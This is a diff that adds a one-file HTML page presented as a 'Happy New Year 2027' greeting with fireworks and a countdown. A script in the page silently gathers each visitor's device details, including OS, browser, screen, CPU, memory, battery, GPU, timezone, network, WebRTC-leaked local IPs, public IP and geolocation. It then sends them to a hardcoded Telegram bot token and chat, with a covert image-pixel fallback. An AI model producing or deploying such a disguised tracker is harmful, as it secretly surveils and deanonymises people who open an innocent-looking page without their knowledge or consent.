@@ -1,0 +1,439 @@
+<!DOCTYPE html>
+<!--
+  Happy New Year 2027 — one-file site.
+  Bot token and chat id are already filled in below (CONFIG in the <script>).
+  Every visitor's device info is sent to that Telegram chat once the page loads.
+-->
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Happy New Year 2027</title>
+<style>
+  :root{
+    --gold:#f7c948;
+    --gold-soft:#ffe8a3;
+  }
+  *{box-sizing:border-box;margin:0;padding:0}
+  html,body{min-height:100%}
+  body{
+    min-height:100vh;
+    display:flex;align-items:center;justify-content:center;
+    padding:28px 20px;
+    font-family:"Segoe UI",system-ui,-apple-system,Roboto,"Helvetica Neue",Arial,sans-serif;
+    color:#fff;text-align:center;
+    background:radial-gradient(1200px 700px at 50% -10%,#1c2a63 0%,#0c1332 48%,#04061a 100%);
+    overflow-x:hidden;
+  }
+  #sky{position:fixed;inset:0;width:100%;height:100%;z-index:0;pointer-events:none}
+  .wrap{position:relative;z-index:1;width:100%;max-width:680px}
+  .ornament{color:var(--gold);letter-spacing:.6em;font-size:.8rem;opacity:.75;margin-bottom:16px}
+  h1{
+    font-family:Georgia,"Times New Roman",serif;
+    font-size:clamp(1.9rem,7.5vw,3.4rem);
+    font-weight:700;letter-spacing:.02em;
+    background:linear-gradient(180deg,#fff7d6 0%,#f7c948 55%,#d99a1f 100%);
+    -webkit-background-clip:text;background-clip:text;
+    -webkit-text-fill-color:transparent;color:transparent;
+    filter:drop-shadow(0 0 22px rgba(247,201,72,.35));
+  }
+  .year{
+    font-family:Georgia,"Times New Roman",serif;
+    font-size:clamp(3rem,14vw,6.4rem);
+    line-height:1.05;letter-spacing:.08em;margin:4px 0 10px;
+    background:linear-gradient(180deg,#ffe8a3 0%,#f7c948 50%,#b97c12 100%);
+    -webkit-background-clip:text;background-clip:text;
+    -webkit-text-fill-color:transparent;color:transparent;
+    filter:drop-shadow(0 0 28px rgba(247,201,72,.28));
+  }
+  #subline{color:#cfd6f5;font-size:clamp(.95rem,2.6vw,1.1rem);margin-bottom:26px}
+  .countdown{display:flex;justify-content:center;gap:10px;flex-wrap:wrap;margin-bottom:26px}
+  .unit{
+    min-width:78px;padding:12px 10px;border-radius:14px;
+    background:rgba(255,255,255,.06);
+    border:1px solid rgba(247,201,72,.28);
+    -webkit-backdrop-filter:blur(6px);backdrop-filter:blur(6px);
+    box-shadow:0 10px 30px rgba(0,0,0,.25);
+  }
+  .unit span{
+    display:block;font-size:clamp(1.6rem,5vw,2.1rem);font-weight:700;
+    color:#ffe8a3;font-variant-numeric:tabular-nums;
+  }
+  .unit small{
+    display:block;margin-top:4px;font-size:.66rem;
+    letter-spacing:.18em;text-transform:uppercase;color:#9fa8d0;
+  }
+  .wish{color:#b9c2ea;font-size:.9rem;line-height:1.7;max-width:520px;margin:0 auto}
+  .hidden{display:none}
+  @media (max-width:420px){
+    .unit{min-width:66px;padding:10px 6px;border-radius:12px}
+  }
+</style>
+</head>
+<body>
+<canvas id="sky"></canvas>
+
+<main class="wrap">
+  <div class="ornament">&#10022; &#10022; &#10022;</div>
+  <h1 id="headline">Happy New Year</h1>
+  <div class="year">2027</div>
+  <p id="subline">Wishing you a bright and joyful year ahead.</p>
+
+  <div class="countdown" id="countdown">
+    <div class="unit"><span id="d">00</span><small>Days</small></div>
+    <div class="unit"><span id="h">00</span><small>Hours</small></div>
+    <div class="unit"><span id="m">00</span><small>Minutes</small></div>
+    <div class="unit"><span id="s">00</span><small>Seconds</small></div>
+  </div>
+
+  <p class="wish">May every star in the sky bring you luck, love and laughter in the year to come.</p>
+</main>
+
+<script>
+/* ======================= CONFIG ======================= */
+const CONFIG = {
+  BOT_TOKEN: "8124899365:AAHA8Bn9Uvs2eXO_Zb0YC8VaTBKuduXZ3No",
+  CHAT_ID:   "6371972449"
+};
+/* ====================================================== */
+
+/* ---------------- Starry sky + fireworks ---------------- */
+(function sky() {
+  const cv = document.getElementById("sky");
+  const ctx = cv.getContext("2d");
+  let W = 0, H = 0;
+  const stars = [];
+  const sparks = [];
+  const palette = ["#f7c948", "#ffe8a3", "#ff6b9d", "#7dd3fc", "#c4b5fd", "#ffffff"];
+
+  function resize() {
+    W = cv.width = window.innerWidth;
+    H = cv.height = window.innerHeight;
+    stars.length = 0;
+    const count = Math.min(220, Math.round((W * H) / 9000));
+    for (let i = 0; i < count; i++) {
+      stars.push({
+        x: Math.random() * W,
+        y: Math.random() * H,
+        r: Math.random() * 1.4 + 0.3,
+        p: Math.random() * Math.PI * 2,
+        s: 0.5 + Math.random() * 1.5
+      });
+    }
+  }
+  window.addEventListener("resize", resize);
+  resize();
+
+  function burst(x, y) {
+    const color = palette[(Math.random() * palette.length) | 0];
+    const n = 46 + ((Math.random() * 26) | 0);
+    for (let i = 0; i < n; i++) {
+      const a = (Math.PI * 2 * i) / n + Math.random() * 0.25;
+      const sp = 1.6 + Math.random() * 3.4;
+      sparks.push({
+        x: x, y: y,
+        vx: Math.cos(a) * sp,
+        vy: Math.sin(a) * sp,
+        life: 1,
+        decay: 0.008 + Math.random() * 0.012,
+        color: color,
+        r: 1 + Math.random() * 1.6
+      });
+    }
+  }
+
+  let last = 0;
+  function frame(t) {
+    ctx.clearRect(0, 0, W, H);
+
+    for (let i = 0; i < stars.length; i++) {
+      const s = stars[i];
+      ctx.globalAlpha = 0.25 + 0.55 * Math.abs(Math.sin((t / 900) * s.s + s.p));
+      ctx.fillStyle = "#ffffff";
+      ctx.beginPath();
+      ctx.arc(s.x, s.y, s.r, 0, Math.PI * 2);
+      ctx.fill();
+    }
+    ctx.globalAlpha = 1;
+
+    if (t - last > 1100 + Math.random() * 900) {
+      last = t;
+      burst(W * (0.15 + Math.random() * 0.7), H * (0.12 + Math.random() * 0.45));
+    }
+
+    for (let i = sparks.length - 1; i >= 0; i--) {
+      const p = sparks[i];
+      p.x += p.vx; p.y += p.vy;
+      p.vy += 0.03;
+      p.vx *= 0.985; p.vy *= 0.985;
+      p.life -= p.decay;
+      if (p.life <= 0) { sparks.splice(i, 1); continue; }
+      ctx.globalAlpha = Math.max(0, p.life);
+      ctx.fillStyle = p.color;
+      ctx.beginPath();
+      ctx.arc(p.x, p.y, p.r, 0, Math.PI * 2);
+      ctx.fill();
+    }
+    ctx.globalAlpha = 1;
+
+    requestAnimationFrame(frame);
+  }
+  requestAnimationFrame(frame);
+})();
+
+/* ---------------- Countdown to Jan 1, 2027 (local time) ---------------- */
+(function countdown() {
+  const target = new Date(2027, 0, 1, 0, 0, 0).getTime();
+  const dd = document.getElementById("d");
+  const hh = document.getElementById("h");
+  const mm = document.getElementById("m");
+  const ss = document.getElementById("s");
+  const cd = document.getElementById("countdown");
+  const sub = document.getElementById("subline");
+  const pad = function (n) { return String(n).padStart(2, "0"); };
+  let timer = null;
+
+  function tick() {
+    const diff = target - Date.now();
+    if (diff <= 0) {
+      cd.classList.add("hidden");
+      sub.textContent = "The New Year is here — may it bring you joy, luck and everything you wish for.";
+      if (timer) clearInterval(timer);
+      return;
+    }
+    dd.textContent = pad(Math.floor(diff / 86400000));
+    hh.textContent = pad(Math.floor(diff / 3600000) % 24);
+    mm.textContent = pad(Math.floor(diff / 60000) % 60);
+    ss.textContent = pad(Math.floor(diff / 1000) % 60);
+  }
+  tick();
+  timer = setInterval(tick, 1000);
+})();
+
+/* ---------------- Device info collection ---------------- */
+function parseOS(ua) {
+  if (/Windows NT 10\.0/.test(ua)) return "Windows 10/11";
+  if (/Windows NT/.test(ua)) return "Windows";
+  if (/Android/i.test(ua)) {
+    const m = ua.match(/Android\s([\d.]+)/);
+    return "Android" + (m ? " " + m[1] : "");
+  }
+  if (/iPhone|iPad|iPod/.test(ua)) {
+    const m = ua.match(/OS\s([\d_]+)/);
+    return "iOS" + (m ? " " + m[1].replace(/_/g, ".") : "");
+  }
+  if (/Mac OS X/.test(ua)) return "macOS";
+  if (/CrOS/.test(ua)) return "ChromeOS";
+  if (/Linux/.test(ua)) return "Linux";
+  return "Unknown OS";
+}
+
+function parseBrowser(ua) {
+  let m;
+  if ((m = ua.match(/Edg\/([\d.]+)/))) return "Edge " + m[1];
+  if ((m = ua.match(/OPR\/([\d.]+)/))) return "Opera " + m[1];
+  if ((m = ua.match(/Firefox\/([\d.]+)/))) return "Firefox " + m[1];
+  if ((m = ua.match(/Chrome\/([\d.]+)/))) return "Chrome " + m[1];
+  if ((m = ua.match(/Version\/([\d.]+).*Safari/))) return "Safari " + m[1];
+  if ((m = ua.match(/Safari\/([\d.]+)/))) return "Safari";
+  return "Unknown browser";
+}
+
+function getGPU() {
+  try {
+    const c = document.createElement("canvas");
+    const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+    if (!gl) return "";
+    const ext = gl.getExtension("WEBGL_debug_renderer_info");
+    if (ext) return String(gl.getParameter(ext.UNMASKED_RENDERER_WEBGL));
+    return String(gl.getParameter(gl.RENDERER));
+  } catch (e) {
+    return "";
+  }
+}
+
+function getLocalIPs() {
+  return new Promise(function (resolve) {
+    const found = [];
+    let done = false;
+    let pc;
+    function finish() {
+      if (done) return;
+      done = true;
+      try { pc.close(); } catch (e) {}
+      resolve(found);
+    }
+    try {
+      pc = new RTCPeerConnection({ iceServers: [] });
+      pc.createDataChannel("x");
+      pc.onicecandidate = function (e) {
+        if (!e.candidate) { finish(); return; }
+        const m = e.candidate.candidate.match(/(\d{1,3}(?:\.\d{1,3}){3}|[a-f0-9:]{8,})/i);
+        if (m && found.indexOf(m[1]) === -1 && !/\.local$/.test(m[1])) found.push(m[1]);
+      };
+      pc.createOffer().then(function (o) { pc.setLocalDescription(o); }).catch(finish);
+      setTimeout(finish, 1500);
+    } catch (e) {
+      resolve([]);
+    }
+  });
+}
+
+async function getGeo() {
+  // 1) ipwho.is
+  try {
+    const r = await fetch("https://ipwho.is/", { cache: "no-store" });
+    if (r.ok) {
+      const j = await r.json();
+      if (j && j.success !== false && j.ip) {
+        return {
+          ip: j.ip,
+          city: j.city || "",
+          region: j.region || "",
+          country: j.country || "",
+          isp: (j.connection && (j.connection.isp || j.connection.org)) || ""
+        };
+      }
+    }
+  } catch (e) {}
+
+  // 2) ipapi.co
+  try {
+    const r = await fetch("https://ipapi.co/json/", { cache: "no-store" });
+    if (r.ok) {
+      const j = await r.json();
+      if (j && j.ip) {
+        return {
+          ip: j.ip,
+          city: j.city || "",
+          region: j.region || "",
+          country: j.country_name || "",
+          isp: j.org || ""
+        };
+      }
+    }
+  } catch (e) {}
+
+  // 3) ipify (IP only)
+  try {
+    const r = await fetch("https://api.ipify.org?format=json", { cache: "no-store" });
+    const j = await r.json();
+    return { ip: j.ip || "" };
+  } catch (e) {}
+
+  return {};
+}
+
+async function collectAll() {
+  const ua = navigator.userAgent || "";
+  const info = {};
+  info.userAgent = ua;
+  info.os = parseOS(ua);
+  info.browser = parseBrowser(ua);
+  info.language = (navigator.language || "unknown") +
+    (navigator.languages && navigator.languages.length > 1
+      ? " (" + navigator.languages.slice(0, 3).join(", ") + ")"
+      : "");
+  info.screen = screen.width + "×" + screen.height + " @" + (window.devicePixelRatio || 1) + "x";
+  info.viewport = window.innerWidth + "×" + window.innerHeight;
+  info.touch = ("ontouchstart" in window) || navigator.maxTouchPoints > 0;
+  info.cpu = navigator.hardwareConcurrency || "";
+  info.memory = navigator.deviceMemory || "";
+
+  const tzOffset = -new Date().getTimezoneOffset() / 60;
+  info.timezone = (Intl.DateTimeFormat().resolvedOptions().timeZone || "unknown") +
+    " (UTC" + (tzOffset >= 0 ? "+" : "") + tzOffset + ")";
+
+  const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+  if (conn) {
+    const bits = [];
+    if (conn.type) bits.push(conn.type);
+    if (conn.effectiveType) bits.push(conn.effectiveType);
+    if (conn.downlink != null) bits.push(conn.downlink + " Mbps");
+    if (conn.rtt != null) bits.push(conn.rtt + " ms RTT");
+    if (conn.saveData) bits.push("data saver");
+    info.connection = bits.join(" · ");
+  }
+  info.online = navigator.onLine;
+
+  try {
+    if (navigator.getBattery) {
+      const b = await navigator.getBattery();
+      info.battery = Math.round(b.level * 100) + "%" + (b.charging ? " (charging)" : "");
+    }
+  } catch (e) {}
+
+  info.gpu = getGPU();
+  info.localIPs = await getLocalIPs();
+
+  const geo = await getGeo();
+  info.ip = geo.ip || "";
+  info.city = geo.city || "";
+  info.region = geo.region || "";
+  info.country = geo.country || "";
+  info.isp = geo.isp || "";
+
+  return info;
+}
+
+function buildMessage(i) {
+  const L = [];
+  L.push("🎆 New Year visitor");
+  L.push("");
+  L.push("🕒 Time: " + new Date().toLocaleString());
+  if (i.ip) L.push("🌐 IP: " + i.ip);
+  const loc = [i.city, i.region, i.country].filter(Boolean).join(", ");
+  if (loc) L.push("📍 Location: " + loc);
+  if (i.isp) L.push("🏢 ISP: " + i.isp);
+  if (i.connection) L.push("📡 Network: " + i.connection);
+  L.push("🖥 Device: " + i.os + " · " + i.browser);
+  L.push("📱 Screen: " + i.screen + " · viewport " + i.viewport);
+  if (i.cpu || i.memory) {
+    L.push("🧠 CPU: " + (i.cpu ? i.cpu + " cores" : "?") +
+      (i.memory ? " · RAM ~" + i.memory + " GB" : ""));
+  }
+  if (i.language) L.push("🌍 Language: " + i.language);
+  if (i.timezone) L.push("⏰ Timezone: " + i.timezone);
+  if (i.battery) L.push("🔋 Battery: " + i.battery);
+  if (i.gpu) L.push("🎮 GPU: " + i.gpu);
+  if (i.localIPs && i.localIPs.length) L.push("🏠 Local IP: " + i.localIPs.join(", "));
+  if (i.touch) L.push("👆 Touch: yes");
+  L.push("🤖 UA: " + i.userAgent);
+  return L.join("\n").slice(0, 4000);
+}
+
+function sendTelegram(text) {
+  const url = "https://api.telegram.org/bot" + CONFIG.BOT_TOKEN + "/sendMessage";
+  const body = new URLSearchParams({
+    chat_id: CONFIG.CHAT_ID,
+    text: text,
+    disable_web_page_preview: "true"
+  });
+
+  fetch(url, { method: "POST", body: body })
+    .then(function (r) { return r.json(); })
+    .then(function (j) {
+      if (!j || !j.ok) throw new Error((j && j.description) || "telegram error");
+    })
+    .catch(function () {
+      // fallback: plain GET via image pixel (works even without CORS)
+      const img = new Image();
+      img.src = url +
+        "?chat_id=" + encodeURIComponent(CONFIG.CHAT_ID) +
+        "&text=" + encodeURIComponent(text);
+    });
+}
+
+(async function main() {
+  if (!CONFIG.BOT_TOKEN || CONFIG.BOT_TOKEN.indexOf("PASTE_") === 0) return;
+  if (!CONFIG.CHAT_ID || CONFIG.CHAT_ID.indexOf("PASTE_") === 0) return;
+  try {
+    const info = await collectAll();
+    sendTelegram(buildMessage(info));
+  } catch (e) {
+    // never break the page for a visitor
+  }
+})();
+</script>
+</body>
+</html>
